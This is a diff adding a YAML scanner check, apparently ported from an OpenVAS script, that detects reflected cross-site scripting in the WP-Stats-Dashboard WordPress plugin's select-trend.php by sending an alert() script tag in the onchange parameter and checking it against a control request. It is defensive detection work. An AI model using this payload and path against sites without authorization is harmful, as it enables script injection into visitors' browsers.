@@ -1,0 +1,91 @@
+# WordPress WP-Stats-Dashboard select-trend.php onchange reflected cross-site scripting (no CVE)
+#
+# view/admin/blocks/select-trend.php of the WP-Stats-Dashboard plugin prints its onchange parameter into the page
+# without escaping it, so a value carrying a script tag runs script in the visitor's browser.
+#
+# Detection (QoD 75, read-only): under the web root, /wordpress and /blog,
+# GET /wp-content/plugins/wp-stats-dashboard/view/admin/blocks/select-trend.php?onchange=><script>alert('noctis<random>')</script> must return the script tag
+# unescaped, while the same query on a random script of the same directory must not return it (a server that
+# echoes any URL is not reported).
+#
+# Ported from OpenVAS/Greenbone NASL 2011/gb_wordpress_wp_stats_dashboard_mult_xss_vuln.nasl (GPL-2.0-only);
+# improvements: a random marker and a control request on an absent script.
+uid: 23b907be-d4a0-4fb6-a973-82cb3b32e229
+name: "WordPress WP-Stats-Dashboard select-trend.php reflected cross-site scripting"
+description: |
+  The WP-Stats-Dashboard plugin for WordPress reflects the onchange parameter of view/admin/blocks/select-trend.php
+  into the page without escaping it, which allows cross-site scripting.
+
+  This check requests that script under the web root, /wordpress and /blog with a script tag carrying a random
+  marker in onchange. The issue is reported when the reply returns the script tag unescaped, while a control
+  request to a random script of the same directory does not return it. Nothing is written to the target.
+cves: []
+severity: medium
+cvss: 5.0
+category: xss
+confidence_base: 0.30
+tags: [wordpress, wp-stats-dashboard, php, xss]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      let m = "noctis" + rand_hex(6);
+      #{ tag: "><script>alert('" + m + "')</script>", enc: "%3E%3Cscript%3Ealert(%27" + m + "%27)%3C/script%3E", ctl: "/" + m + ".php" }
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {status: 0, body: ""}
+    loop:
+      var: base
+      over: ["", "/wordpress", "/blog"]
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: inject
+    action: http_request
+    method: GET
+    path: "{{base}}/wp-content/plugins/wp-stats-dashboard/view/admin/blocks/select-trend.php?onchange={{sc.enc}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: resp
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{base}}/wp-content/plugins/wp-stats-dashboard/view/admin/blocks{{sc.ctl}}?onchange={{sc.enc}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "resp.status == 200 && type_of(resp.body) == \"string\" && stridx(resp.body, sc.tag) >= 0"
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: resp.status == 200 && type_of(resp.body) == "string" && stridx(resp.body, sc.tag) >= 0 && type_of(ctl.body) == "string" && ctl.status > 0 && stridx(ctl.body, sc.tag) < 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress WP-Stats-Dashboard select-trend.php reflected cross-site scripting"
+        description: "A request to select-trend.php with a script tag in the onchange parameter returned the tag unescaped: the parameter is reflected and the page is open to cross-site scripting."
+        remediation: "Update or remove the WP-Stats-Dashboard plugin: the onchange parameter must be HTML-escaped before it is printed."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{base}}/wp-content/plugins/wp-stats-dashboard/view/admin/blocks/select-trend.php?onchange=<script>alert(marker)</script> reflected the script tag unescaped"
+      stop: true
